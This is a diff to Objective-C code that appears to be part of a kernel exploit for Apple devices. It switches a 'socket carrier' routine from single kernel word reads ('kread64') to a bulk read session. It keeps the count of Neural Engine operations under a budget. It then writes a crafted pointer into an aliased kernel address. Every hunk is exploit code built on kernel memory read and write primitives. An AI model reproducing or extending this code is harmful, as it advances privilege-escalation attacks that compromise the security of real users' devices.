@@ -4861,17 +4861,33 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     __block NSString *failure = nil;
     __block NSError *operationError = nil;
     __block NSUInteger reads = 0;
+    __block BOOL bulkActive = NO;
     BOOL (^readWord)(uint64_t, uint64_t *, NSString *) =
         ^BOOL(uint64_t address, uint64_t *value, NSString *label) {
             if (reads >= 64) {
                 failure = @"socket carrier setup reached its 64-read limit";
                 return NO;
             }
-            if (![self read64AtAddress:address value:value
-                                 error:&operationError]) {
-                failure = [NSString stringWithFormat:@"%@ read failed: %@",
-                    label, operationError.localizedDescription ?: @"unknown"];
-                return NO;
+            if (bulkActive) {
+                uint64_t raw = 0;
+                if (![self bulkReadAtAddress:address output:&raw
+                                        size:sizeof(raw)
+                                       error:&operationError]) {
+                    failure = [NSString stringWithFormat:
+                        @"%@ bulk read failed: %@",
+                        label,
+                        operationError.localizedDescription ?: @"unknown"];
+                    return NO;
+                }
+                *value = raw;
+            } else {
+                if (![self read64AtAddress:address value:value
+                                     error:&operationError]) {
+                    failure = [NSString stringWithFormat:@"%@ read failed: %@",
+                        label,
+                        operationError.localizedDescription ?: @"unknown"];
+                    return NO;
+                }
             }
             ++reads;
             [_transport checkpointBatchedJournal];
@@ -4987,6 +5003,20 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                     IsSocketPreflightPointer(hashTable),
                     hashTable & 7];
                 break;
+            }
+            // Switch to KBULK for all remaining reads.  kread64 costs
+            // ~15 ANE ops per read; each KBULK retarget costs ~2 via
+            // host_statistics.  This keeps the total ANE budget under ~70.
+            {
+                NSError *bulkErr = nil;
+                if ([self beginBulkReadSessionWithError:&bulkErr]) {
+                    bulkActive = YES;
+                    [self emit:@"KBULK_CARRIER bulk read session active"];
+                } else {
+                    [self emit:[NSString stringWithFormat:
+                        @"KBULK_CARRIER fallback to kread64: %@",
+                        bulkErr.localizedDescription ?: @"unknown"]];
+                }
             }
             uint64_t rawLink = 0;
             if (!readWord(hashTable + index * 8, &rawLink,
@@ -5264,7 +5294,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                     (unsigned long long)sockOffset,
                     Hex64(sockAliasTarget)]];
 
-                // 5) Write tail pointer via ANE to the alias
+                // 5) End KBULK before ANE write operations.
+                if (bulkActive) {
+                    NSError *endErr = nil;
+                    [self endBulkReadSessionWithError:&endErr];
+                    bulkActive = NO;
+                    [self emit:@"KBULK_CARRIER bulk read session ended"];
+                }
+                // Write tail pointer via ANE to the alias
                 if (![self write64ExactAtAddress:sockAliasTarget
                                            value:pageAlias + 0x100
                                            error:&operationError]) {
@@ -5416,6 +5453,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             passed = YES;
             fprintf(stderr, "SOCKET CARRIER: ALL CHECKS PASSED\n");
         } while (0);
+        if (bulkActive) {
+            NSError *cleanErr = nil;
+            [self endBulkReadSessionWithError:&cleanErr];
+            bulkActive = NO;
+        }
         if (!passed) {
             fprintf(stderr, "SOCKET CARRIER: FAIL reason=%s\n",
                 failure ? [failure UTF8String] : "unknown");
